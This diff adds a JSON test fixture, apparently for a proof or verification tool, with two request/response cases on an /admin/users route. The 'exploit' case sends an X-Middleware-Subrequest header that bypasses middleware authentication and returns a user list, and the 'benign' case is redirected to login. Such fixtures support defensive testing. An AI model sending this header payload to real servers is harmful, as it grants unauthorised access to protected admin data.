@@ -1,0 +1,41 @@
+{
+  "format": "murk.seal.prove/v1",
+  "cases": [
+    {
+      "id": "exploit-middleware-bypass",
+      "kind": "exploit",
+      "request": {
+        "method": "GET",
+        "path": "/admin/users",
+        "headers": {
+          "X-Middleware-Subrequest": "middleware:middleware:middleware:middleware:middleware"
+        }
+      },
+      "response": {
+        "status": 200,
+        "headers": {
+          "Content-Type": "application/json"
+        },
+        "body": "{\"users\":[\"alice\",\"bob\"]}"
+      }
+    },
+    {
+      "id": "benign-admin",
+      "kind": "benign",
+      "request": {
+        "method": "GET",
+        "path": "/admin/users",
+        "headers": {
+          "Cookie": "session=abc"
+        }
+      },
+      "response": {
+        "status": 307,
+        "headers": {
+          "Location": "/login"
+        },
+        "body": ""
+      }
+    }
+  ]
+}
